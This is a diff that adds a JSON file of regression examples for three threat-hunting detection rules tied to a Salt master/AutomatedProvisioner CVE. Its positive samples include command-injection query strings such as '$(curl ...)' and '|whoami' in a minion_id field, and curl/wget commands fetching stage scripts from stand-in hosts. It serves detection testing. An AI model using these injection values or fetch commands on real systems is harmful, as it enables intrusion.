@@ -1,0 +1,193 @@
+{
+  "schema": 1,
+  "hunt_id": "H-0041",
+  "rules": {
+    "network_connection__outbound_connection_from_salt_master_or_automatedprovisioner.yml": {
+      "rule_sha256": "f08503dab06b56b0aebd517da84c17d509db9f4b6861f662b9b85d0083b87d9a",
+      "source_reference": "https://nvd.nist.gov/vuln/detail/CVE-2026-103406",
+      "review_method": "Offline regression examples from the prior pack plus engineering controls. Independent review pending.",
+      "positive": [
+        {
+          "Image": "/usr/bin/salt-master",
+          "DestinationIp": "198.51.100.77",
+          "DestinationPort": 443,
+          "Initiated": true
+        },
+        {
+          "Image": "/usr/bin/AutomatedProvisioner",
+          "DestinationIp": "203.0.113.42",
+          "DestinationPort": 8443,
+          "Initiated": true
+        },
+        {
+          "Image": "/opt/128technology/bin/AutomatedProvisioner",
+          "DestinationIp": "198.51.100.19",
+          "DestinationPort": 80,
+          "Initiated": true
+        },
+        {
+          "Image": "/usr/local/bin/salt-master",
+          "DestinationIp": "203.0.113.88",
+          "DestinationPort": 4444,
+          "Initiated": true
+        },
+        {
+          "Image": "/opt/bin/salt-master",
+          "Initiated": true,
+          "DestinationPort": 9444,
+          "DestinationIp": "2001:db8:bb::18"
+        }
+      ],
+      "benign": [
+        {
+          "Image": "/usr/bin/salt-master",
+          "DestinationIp": "10.20.30.40",
+          "DestinationPort": 4505,
+          "Initiated": true
+        },
+        {
+          "Image": "/usr/bin/AutomatedProvisioner",
+          "DestinationIp": "192.168.10.25",
+          "DestinationPort": 443,
+          "Initiated": true
+        },
+        {
+          "Image": "/usr/bin/salt-master",
+          "DestinationIp": "172.16.4.12",
+          "DestinationPort": 4506,
+          "Initiated": true
+        },
+        {
+          "Image": "/usr/bin/curl",
+          "DestinationIp": "198.51.100.77",
+          "DestinationPort": 443,
+          "Initiated": true
+        },
+        {
+          "Image": "/opt/bin/salt-master",
+          "Initiated": true,
+          "DestinationPort": 9444
+        },
+        {
+          "Image": "/opt/bin/salt-master",
+          "Initiated": true,
+          "DestinationPort": 9444,
+          "DestinationIp": "127.0.0.2"
+        }
+      ]
+    },
+    "process_creation__suspicious_child_process_spawned_by_salt_master_or_automated.yml": {
+      "rule_sha256": "eb2cb2d9826fe71a6e5246794cca03c5e31f9a458101972073ceab54336e97c6",
+      "source_reference": "https://nvd.nist.gov/vuln/detail/CVE-2026-103406",
+      "review_method": "Offline regression examples from the prior pack plus engineering controls. Independent review pending.",
+      "positive": [
+        {
+          "ParentImage": "/usr/bin/python3",
+          "ParentCommandLine": "/usr/bin/python3 /usr/bin/salt-master",
+          "Image": "/bin/bash",
+          "CommandLine": "/bin/bash -c id"
+        },
+        {
+          "ParentImage": "/usr/bin/salt-master",
+          "Image": "/usr/bin/curl",
+          "CommandLine": "/usr/bin/curl http://198.51.100.77/stage.sh"
+        },
+        {
+          "ParentImage": "/opt/128technology/bin/AutomatedProvisioner",
+          "Image": "/usr/bin/id",
+          "CommandLine": "/usr/bin/id"
+        },
+        {
+          "ParentImage": "/usr/bin/python3.11",
+          "ParentCommandLine": "/usr/bin/python3.11 /opt/128technology/bin/AutomatedProvisioner",
+          "Image": "/usr/bin/wget",
+          "CommandLine": "/usr/bin/wget -q http://203.0.113.9/p"
+        }
+      ],
+      "benign": [
+        {
+          "ParentImage": "/usr/lib/systemd/systemd",
+          "Image": "/bin/bash",
+          "CommandLine": "/bin/bash /usr/local/bin/health.sh"
+        },
+        {
+          "ParentImage": "/usr/bin/salt-master",
+          "Image": "/usr/bin/systemctl",
+          "CommandLine": "/usr/bin/systemctl status salt-minion"
+        },
+        {
+          "ParentImage": "/opt/128technology/bin/AutomatedProvisioner",
+          "Image": "/usr/bin/rsync",
+          "CommandLine": "/usr/bin/rsync -a /etc/128technology /var/backup"
+        },
+        {
+          "ParentImage": "/usr/bin/python3",
+          "ParentCommandLine": "/usr/bin/python3 /usr/local/bin/metrics.py",
+          "Image": "/usr/bin/curl",
+          "CommandLine": "/usr/bin/curl http://127.0.0.1:9100/metrics"
+        },
+        {
+          "ParentImage": "/usr/bin/salt-master",
+          "Image": "/usr/bin/uname"
+        }
+      ]
+    },
+    "webserver__hpe_juniper_session_smart_conductor_salt_minion_id_command_i.yml": {
+      "rule_sha256": "00f07b00a6f2b66dc0e930206ca9be10338e5ddb7a6866abe55cb94ba333f96b",
+      "source_reference": "https://nvd.nist.gov/vuln/detail/CVE-2026-103406",
+      "review_method": "Offline regression examples from the prior pack plus engineering controls. Independent review pending.",
+      "positive": [
+        {
+          "cs-uri-stem": "/salt/key",
+          "cs-uri-query": "minion_id=router1;id"
+        },
+        {
+          "cs-uri-stem": "/minion/register",
+          "cs-uri-query": "id=$(curl%20198.51.100.5)"
+        },
+        {
+          "cs-uri-stem": "/salt/accept",
+          "cs-uri-query": "minion_id=edge1%7Cwhoami"
+        },
+        {
+          "cs-uri-stem": "/minion/auth",
+          "cs-uri-query": "minion_id=node2%26%26uname"
+        }
+      ],
+      "benign": [
+        {
+          "cs-uri-stem": "/salt/key",
+          "cs-uri-query": "minion_id=router-east-01"
+        },
+        {
+          "cs-uri-stem": "/api/v1/status",
+          "cs-uri-query": "filter=a;b"
+        },
+        {
+          "cs-uri-stem": "/minion/register",
+          "cs-uri-query": "minion_id=branch-west-04&region=us-west"
+        },
+        {
+          "cs-uri-stem": "/salt/status",
+          "cs-uri-query": "format=json"
+        },
+        {
+          "cs-uri-stem": "/salt/key",
+          "cs-uri-query": "id=node01&note=a%7Cb"
+        },
+        {
+          "cs-uri-stem": "/salt/key",
+          "cs-uri-query": "other_id=node%7Cexample"
+        },
+        {
+          "cs-uri-stem": "/salt/key",
+          "cs-uri-query": "note=a%7Cb&id=node01"
+        },
+        {
+          "cs-uri-stem": "/salt/key",
+          "cs-uri-query": "minion_id=node&note=a%7Cb"
+        }
+      ]
+    }
+  }
+}
